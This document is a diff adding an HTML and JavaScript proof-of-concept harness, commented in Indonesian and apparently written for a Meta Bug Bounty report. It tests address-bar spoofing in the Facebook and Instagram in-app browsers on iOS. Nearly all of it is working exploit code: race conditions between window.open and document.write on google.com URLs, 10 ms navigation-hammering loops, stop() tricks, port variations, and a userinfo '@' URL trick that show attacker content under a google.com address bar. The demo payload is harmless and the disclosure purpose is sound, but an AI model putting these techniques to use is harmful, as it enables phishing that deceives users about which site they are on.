@@ -1,0 +1,385 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="color-scheme" content="dark">
+<title>PoC Harness — In-App Browser Address Bar Spoofing</title>
+<!--
+  AUTHORIZED RESEARCH PoC
+  Konteks : Meta Bug Bounty, laporan #1028403566843320 (follow-up incomplete fix #699975203019493)
+  Tujuan  : harness satu halaman untuk menguji varian address-bar spoofing di in-app browser
+            Meta (Facebook / Instagram) pada iOS, satu per satu, dengan log terstruktur.
+  Batasan : payload HANYA halaman demo "This is NOT Google!" — tanpa form kredensial,
+            tanpa exfiltration, tanpa penargetan pengguna nyata.
+  Hosting : GitHub Pages (mis. intanjelek.github.io/spoof/poc_harness.html),
+            dibuka lewat in-app browser FB/IG untuk pengujian.
+-->
+<style>
+:root{--bg:#0f1115;--panel:#171b23;--line:#2a3040;--txt:#e8eaf0;--dim:#9aa3b2;--ok:#3ddc84;--err:#ff5c69;--warn:#ffb84d;--info:#6ab7ff;--acc:#9b7dff}
+*{box-sizing:border-box}
+html,body{margin:0}
+body{background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,sans-serif;font-size:clamp(14px,2.7vw,16px);line-height:1.55;padding:0 0 40px}
+.wrap{max-width:720px;margin:0 auto;padding:clamp(12px,3.5vw,24px)}
+.banner{background:#2b1d02;border:1px solid #8a6a1c;color:#ffd479;border-radius:10px;padding:10px 14px;font-size:clamp(12px,2.6vw,13.5px);margin-bottom:16px}
+h1{font-size:clamp(18px,4.6vw,26px);margin:0 0 6px}
+h2{font-size:clamp(15px,3.6vw,19px);margin:24px 0 8px;color:var(--acc)}
+.sub{color:var(--dim);font-size:clamp(12px,2.8vw,14px);margin:0 0 8px}
+ol{padding-left:20px;margin:6px 0;color:var(--dim);font-size:clamp(12px,2.8vw,14px)}
+.legend{border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:10px 0 4px;color:var(--dim);font-size:clamp(11.5px,2.6vw,13.5px);display:grid;gap:6px}
+.btn{display:block;width:100%;text-align:left;background:var(--panel);color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px 12px;margin:7px 0;font-size:clamp(13px,2.9vw,15px);cursor:pointer}
+.btn:active{background:#1f2533}
+.tag{display:inline-block;font-size:10.5px;letter-spacing:.4px;color:var(--acc);border:1px solid var(--acc);border-radius:6px;padding:0 6px;margin-right:8px;vertical-align:1px}
+.btn small{display:block;color:var(--dim);font-size:clamp(11px,2.5vw,12.5px);margin-top:2px}
+.row{display:flex;gap:8px}
+.row .btn{flex:1}
+#log{background:#0a0c10;border:1px solid var(--line);border-radius:10px;padding:10px 12px;max-height:46vh;overflow:auto;font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,monospace;font-size:clamp(11px,2.5vw,13px);white-space:pre-wrap;word-break:break-word}
+.l-ok{color:var(--ok)}.l-err{color:var(--err)}.l-warn{color:var(--warn)}.l-info{color:var(--info)}.l-dim{color:var(--dim)}
+#copyout{width:100%;min-height:140px;margin-top:10px;background:#0a0c10;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-family:ui-monospace,monospace;font-size:12px;display:none}
+code{color:var(--info)}
+@media (max-width:640px){.row{flex-direction:column}}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="banner"><b>AUTHORIZED RESEARCH</b> — PoC untuk laporan Meta Bug Bounty #1028403566843320. Gunakan hanya untuk pengujian Anda sendiri; jangan diarahkan ke pengguna nyata.</div>
+  <h1>PoC Harness — Address Bar Spoofing (In-App Browser Meta)</h1>
+  <p class="sub">Satu halaman: 18 varian uji + diagnostik. Jalankan satu per satu, rekam layar, salin log untuk lampiran laporan.</p>
+
+  <h2>Cara pakai</h2>
+  <ol>
+    <li>Upload file ini ke repo GitHub Pages Anda (mis. <code>spoof/poc_harness.html</code>). Varian V12 otomatis memakai URL halaman ini.</li>
+    <li>Buka link-nya lewat aplikasi Facebook / Instagram (in-app browser), bukan Safari.</li>
+    <li>Rekam layar <i>sebelum</i> tap. Jalankan V0 dan V1 dulu (kontrol), lalu varian lain satu per satu; tutup jendela hasil sebelum tes berikutnya.</li>
+    <li>Akhiri dengan <b>Salin log</b> — lampirkan hasilnya ke laporan Meta.</li>
+  </ol>
+
+  <h2>Cara membaca log</h2>
+  <div class="legend">
+    <div><span class="l-ok">write BERHASIL</span> — tulisan masuk ke dokumen (origin masih sama). Selanjutnya cek jendela baru: apakah spoof benar-benar tampil di layar.</div>
+    <div><span class="l-err">write GAGAL: SecurityError</span> — dokumen sudah cross-origin; jalur tersebut ditambal di versi app ini.</div>
+    <div><span class="l-info">probe SAME-ORIGIN</span> — pada titik waktu itu jendela masih bisa ditulis.</div>
+    <div><span class="l-warn">probe CROSS-ORIGIN</span> — jendela sudah terkunci; write tidak mungkin lewat jalur ini.</div>
+  </div>
+
+  <h2>Varian uji</h2>
+  <div id="variants"></div>
+
+  <div class="row">
+    <button class="btn" id="b-stop">Stop semua interval</button>
+    <button class="btn" id="b-probe">Probe jendela terakhir</button>
+  </div>
+  <div class="row">
+    <button class="btn" id="b-copy">Salin log</button>
+    <button class="btn" id="b-clear">Bersihkan log</button>
+  </div>
+  <textarea id="copyout" readonly spellcheck="false"></textarea>
+
+  <h2>Log</h2>
+  <div id="log"></div>
+</div>
+
+<script>
+'use strict';
+
+function payloadHTML() {
+  return '<div style="text-align:center;font-family:Arial,Helvetica,sans-serif;background:#fff;color:#202124;min-height:100vh;padding-top:60px;">'
+    + '<img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_160x56dp.png" alt="Google" style="margin-bottom:24px" onerror="this.style.display=\'none\'">'
+    + '<h1 style="color:#d93025;font-size:28px;margin:8px 0;">This is NOT Google!</h1>'
+    + '<p style="margin:6px 16px;">Halaman ini BUKAN google.com — seluruh konten di bawah kendali attacker, tetapi address bar menampilkan google.com.</p>'
+    + '<p style="color:#5f6368;">PoC #1028403566843320 · ditulis: ' + new Date().toISOString() + '</p>'
+    + '</div>';
+}
+
+if (location.hash === '#payload') {
+  document.body.innerHTML = payloadHTML();
+  document.title = 'Google';
+} else {
+
+var CSI = 'https://www.google.com/csi';
+var G8 = 'https://www.google.com:8000';
+var t0 = Date.now();
+var logEl = document.getElementById('log');
+var logs = [];
+try { logs = JSON.parse(localStorage.getItem('poclog') || '[]') || []; } catch (e) { logs = []; }
+
+function save() { try { localStorage.setItem('poclog', JSON.stringify(logs.slice(-600))); } catch (e) {} }
+function stamp() { return '[+' + ((Date.now() - t0) / 1000).toFixed(1) + 's] '; }
+function render(line) {
+  var s = document.createElement('div');
+  s.className = 'l-' + (line.c || 'dim');
+  s.textContent = line.t + line.m;
+  logEl.appendChild(s);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+function log(msg, cls) {
+  var line = { t: stamp(), m: msg, c: cls || 'dim' };
+  logs.push(line);
+  if (logs.length > 600) logs = logs.slice(-600);
+  save();
+  render(line);
+}
+
+var lastWin = null;
+var timers = [];
+
+function tryWrite(win, label, quiet) {
+  try {
+    win.document.write(payloadHTML());
+    win.document.close();
+    if (!quiet) log(label + ' → document.write BERHASIL (cek jendela baru)', 'ok');
+    return true;
+  } catch (e) {
+    if (!quiet) log(label + ' → write GAGAL: ' + e.name + ' (' + e.message + ')', 'err');
+    return false;
+  }
+}
+
+function probe(win, label) {
+  if (!win) { log(label + ' → tidak ada referensi jendela', 'warn'); return; }
+  try {
+    var rs = win.document.readyState;
+    var href;
+    try { href = win.location.href; } catch (e2) { href = 'SEC_ERR(cross-origin)'; }
+    log(label + ' → readyState=' + rs + ' | location=' + href + ' | dokumen SAME-ORIGIN (bisa ditulis)', 'info');
+  } catch (e) {
+    log(label + ' → CROSS-ORIGIN (' + e.name + ') → write pasti diblokir', 'warn');
+  }
+}
+
+function openWin(url, label) {
+  var w = window.open(url);
+  if (w) lastWin = w;
+  else log(label + ' → window.open diblokir / null', 'err');
+  return w;
+}
+
+function hammer(win, url, ms, label) {
+  var id = setInterval(function () {
+    tryWrite(win, '', true);
+    try { win.location.assign(url); } catch (e) {}
+  }, ms);
+  timers.push(id);
+  log(label + ' → hammer aktif tiap ' + ms + 'ms (assign ' + url + ')', 'info');
+}
+
+function v0() {
+  log('V0 KONTROL: payload lama yang sudah dipatch — HARUS GAGAL', 'info');
+  var w = openWin(CSI, 'V0');
+  if (!w) return;
+  setTimeout(function () { tryWrite(w, 'V0 (50ms)'); }, 50);
+}
+
+function v1() {
+  log('V1 KONTROL: vektor Anda — :8000 + write instan + interval assign', 'info');
+  var w = openWin(G8, 'V1');
+  if (!w) return;
+  tryWrite(w, 'V1 (instan)');
+  hammer(w, G8, 10, 'V1');
+}
+
+function v2() {
+  log('V2: write SINKRON pra-commit di /csi (tanpa jeda)', 'info');
+  var w = openWin(CSI, 'V2');
+  if (!w) return;
+  tryWrite(w, 'V2 (sinkron)');
+}
+
+function v3(kind) {
+  log('V3' + kind + ': write timing alternatif di /csi', 'info');
+  var w = openWin(CSI, 'V3' + kind);
+  if (!w) return;
+  if (kind === 'a') setTimeout(function () { tryWrite(w, 'V3a (setTimeout 0)'); }, 0);
+  else if (kind === 'b') requestAnimationFrame(function () { tryWrite(w, 'V3b (rAF)'); });
+  else Promise.resolve().then(function () { tryWrite(w, 'V3c (microtask)'); });
+}
+
+function v4() {
+  log('V4: /csi + hammer write+assign 10ms (navigasi tak pernah selesai)', 'info');
+  var w = openWin(CSI, 'V4');
+  if (!w) return;
+  tryWrite(w, 'V4 (instan)');
+  hammer(w, CSI, 10, 'V4');
+}
+
+function v5() {
+  log('V5: /csi → stop() pada 20ms → write + hammer', 'info');
+  var w = openWin(CSI, 'V5');
+  if (!w) return;
+  setTimeout(function () {
+    try { w.stop(); log('V5 → stop() terkirim', 'info'); } catch (e) { log('V5 → stop() gagal: ' + e.name, 'err'); }
+    tryWrite(w, 'V5 (post-stop)');
+    hammer(w, CSI, 10, 'V5');
+  }, 20);
+}
+
+function v6() {
+  log('V6: about:blank → write → navigasi gagal :8000 (uji konten bertahan)', 'info');
+  var w = openWin('about:blank', 'V6');
+  if (!w) return;
+  tryWrite(w, 'V6 (about:blank)');
+  setTimeout(function () {
+    try {
+      w.location.assign(G8);
+      log('V6 → navigasi :8000 dikirim — amati apakah konten bertahan', 'info');
+    } catch (e) { log('V6 → assign gagal: ' + e.name, 'err'); }
+  }, 300);
+}
+
+function v7() {
+  log('V7: matriks delay write di :8000 (0 / 100 / 300 / 1000 ms)', 'info');
+  var w = openWin(G8, 'V7');
+  if (!w) return;
+  [0, 100, 300, 1000].forEach(function (ms) {
+    setTimeout(function () { tryWrite(w, 'V7 (delay ' + ms + 'ms)'); }, ms);
+  });
+}
+
+function v8() {
+  log('V8: :8000 + keep-alive location.replace 10ms', 'info');
+  var w = openWin(G8, 'V8');
+  if (!w) return;
+  tryWrite(w, 'V8 (instan)');
+  var id = setInterval(function () { try { w.location.replace(G8); } catch (e) {} }, 10);
+  timers.push(id);
+  log('V8 → replace-hammer aktif', 'info');
+}
+
+function v9() {
+  log('V9: :8000 + keep-alive location.href 10ms', 'info');
+  var w = openWin(G8, 'V9');
+  if (!w) return;
+  tryWrite(w, 'V9 (instan)');
+  var id = setInterval(function () { try { w.location.href = G8; } catch (e) {} }, 10);
+  timers.push(id);
+  log('V9 → href-hammer aktif', 'info');
+}
+
+function v10() {
+  log('V10: :8000 write SEKALI tanpa keep-alive', 'info');
+  var w = openWin(G8, 'V10');
+  if (!w) return;
+  tryWrite(w, 'V10 (sekali)');
+}
+
+var v11stage = 0;
+var v11win = null;
+function v11() {
+  if (v11stage === 0) {
+    log('V11 tahap 1: jendela /csi dibuka — TAP LAGI tombol ini untuk menulis', 'info');
+    v11win = openWin(CSI, 'V11');
+    if (v11win) v11stage = 1;
+  } else {
+    log('V11 tahap 2: write post-interaksi', 'info');
+    if (v11win) tryWrite(v11win, 'V11 (post-interaksi)');
+    v11stage = 0;
+  }
+}
+
+function v12() {
+  if (!location.host) { log('V12: file harus di-hosting (bukan file://) agar URL @ valid', 'warn'); return; }
+  var target = 'https://www.google.com@' + location.host + location.pathname + '#payload';
+  log('V12: userinfo/@ trick → ' + target, 'info');
+  var w = window.open(target);
+  if (w) lastWin = w;
+  log('V12 → bandingkan address bar (google.com?) dengan konten (halaman PoC ini)', 'info');
+}
+
+function v13(url, tag) {
+  log('DIAG ' + tag + ': sampling akses dokumen tiap 200ms selama 3 detik', 'info');
+  var w = openWin(url, 'DIAG');
+  if (!w) return;
+  var n = 0;
+  var id = setInterval(function () {
+    n++;
+    probe(w, 'DIAG ' + tag + ' t=' + (n * 200) + 'ms');
+    if (n >= 15) { clearInterval(id); log('DIAG ' + tag + ' selesai', 'info'); }
+  }, 200);
+  timers.push(id);
+}
+
+function v14() {
+  log('V14: port matrix :8000 / :8443 / :81 / :1 — write instan semua', 'info');
+  ['8000', '8443', '81', '1'].forEach(function (p) {
+    var w = window.open('https://www.google.com:' + p);
+    if (w) lastWin = w;
+    else { log('V14 port ' + p + ' → window.open null', 'err'); return; }
+    tryWrite(w, 'V14 port ' + p);
+  });
+}
+
+var VARIANTS = [
+  { tag: 'KONTROL', title: 'V0 — Payload lama (harus GAGAL)', desc: 'Buka /csi → setTimeout 50ms → write. Kalau ini malah berhasil, patch di versi app Anda berbeda.', fn: function(){ v0(); } },
+  { tag: 'KONTROL', title: 'V1 — Vektor :8000 Anda', desc: 'Write instan + interval assign 10ms. Menentukan apakah vektor lama masih hidup di versi app sekarang.', fn: function(){ v1(); } },
+  { tag: 'TIMING', title: 'V2 — Write sinkron pra-commit di /csi', desc: 'Tulis segera setelah window.open tanpa jeda — mengincar dokumen yang belum commit.', fn: function(){ v2(); } },
+  { tag: 'TIMING', title: 'V3a — setTimeout(0) di /csi', desc: 'Write pada tick timer pertama, sebelum load selesai.', fn: function(){ v3('a'); } },
+  { tag: 'TIMING', title: 'V3b — requestAnimationFrame di /csi', desc: 'Write pada frame render pertama.', fn: function(){ v3('b'); } },
+  { tag: 'TIMING', title: 'V3c — Microtask (Promise) di /csi', desc: 'Write pada microtask — lebih awal dari setTimeout 0.', fn: function(){ v3('c'); } },
+  { tag: 'RACE', title: 'V4 — /csi + hammer write+assign 10ms', desc: 'Navigasi di-restart tiap 10ms sehingga tidak pernah selesai commit.', fn: function(){ v4(); } },
+  { tag: 'RACE', title: 'V5 — /csi + stop() 20ms lalu write', desc: 'Membekukan navigasi manual, lalu menulis ke dokumen yang masih inherited-origin.', fn: function(){ v5(); } },
+  { tag: 'BLANK', title: 'V6 — about:blank → write → navigasi gagal', desc: 'Uji apakah konten yang sudah ditulis bertahan saat navigasi ke :8000 gagal.', fn: function(){ v6(); } },
+  { tag: 'WINDOW', title: 'V7 — Matriks delay write di :8000', desc: 'Write pada 0/100/300/1000ms — memetakan kapan dokumen terkunci.', fn: function(){ v7(); } },
+  { tag: 'KEEPALIVE', title: 'V8 — :8000 + location.replace', desc: 'Keep-alive memakai replace() alih-alih assign().', fn: function(){ v8(); } },
+  { tag: 'KEEPALIVE', title: 'V9 — :8000 + location.href', desc: 'Keep-alive memakai assignment href.', fn: function(){ v9(); } },
+  { tag: 'KEEPALIVE', title: 'V10 — :8000 write sekali (tanpa interval)', desc: 'Uji apakah justru interval keep-alive yang memicu deteksi patch.', fn: function(){ v10(); } },
+  { tag: 'INTERAKSI', title: 'V11 — Write setelah interaksi kedua (2 tap)', desc: 'Tap 1 membuka /csi, tap 2 menulis. Patch mungkin hanya memeriksa saat window.open.', fn: function(){ v11(); } },
+  { tag: 'BAR', title: 'V12 — Userinfo/@ trick (uji parsing bar)', desc: 'https://www.google.com@&lt;halaman ini&gt;#payload — tanpa write; murni uji tampilan address bar.', fn: function(){ v12(); } },
+  { tag: 'DIAG', title: 'V13a — Timeline akses dokumen :8000', desc: 'Sampling 3 detik: kapan dokumen berubah jadi cross-origin?', fn: function(){ v13(G8, ':8000'); } },
+  { tag: 'DIAG', title: 'V13b — Timeline akses dokumen /csi', desc: 'Sama, untuk URL yang benar-benar memuat konten Google.', fn: function(){ v13(CSI, '/csi'); } },
+  { tag: 'PORT', title: 'V14 — Port matrix :8000/:8443/:81/:1', desc: 'Write instan di 4 port — membuktikan blokir per-port atau aturan umum.', fn: function(){ v14(); } }
+];
+
+var box = document.getElementById('variants');
+VARIANTS.forEach(function (v) {
+  var b = document.createElement('button');
+  b.className = 'btn';
+  b.innerHTML = '<span class="tag">' + v.tag + '</span>' + v.title + (v.desc ? '<small>' + v.desc + '</small>' : '');
+  b.addEventListener('click', function () {
+    try { v.fn(); } catch (e) { log(v.tag + ' → error: ' + e.name + ' (' + e.message + ')', 'err'); }
+  });
+  box.appendChild(b);
+});
+
+document.getElementById('b-stop').addEventListener('click', function () {
+  var n = timers.length;
+  timers.forEach(function (id) { clearInterval(id); });
+  timers.length = 0;
+  log('Semua interval dihentikan (' + n + ')', 'info');
+});
+
+document.getElementById('b-probe').addEventListener('click', function () {
+  probe(lastWin, 'PROBE jendela terakhir');
+});
+
+document.getElementById('b-copy').addEventListener('click', function () {
+  var txt = logs.map(function (l) { return l.t + l.m; }).join('\n');
+  var ta = document.getElementById('copyout');
+  ta.style.display = 'block';
+  ta.value = txt;
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(txt).then(
+      function () { log('Log tersalin ke clipboard', 'ok'); },
+      function () { log('Clipboard diblokir — salin manual dari kotak di bawah', 'warn'); }
+    );
+  } else {
+    log('Clipboard API tidak tersedia — salin manual dari kotak di bawah', 'warn');
+  }
+});
+
+document.getElementById('b-clear').addEventListener('click', function () {
+  logs = [];
+  save();
+  logEl.innerHTML = '';
+  log('Log dibersihkan', 'info');
+});
+
+logs.forEach(render);
+log('Harness dibuka · ' + new Date().toISOString(), 'info');
+log('UA: ' + navigator.userAgent, 'dim');
+log('Layar: ' + screen.width + 'x' + screen.height + ' · dpr=' + (window.devicePixelRatio || 1), 'dim');
+log('Petunjuk: write BERHASIL belum tentu spoof tampil — selalu cek jendela baru secara visual.', 'warn');
+
+}
+</script>
+</body>
+</html>
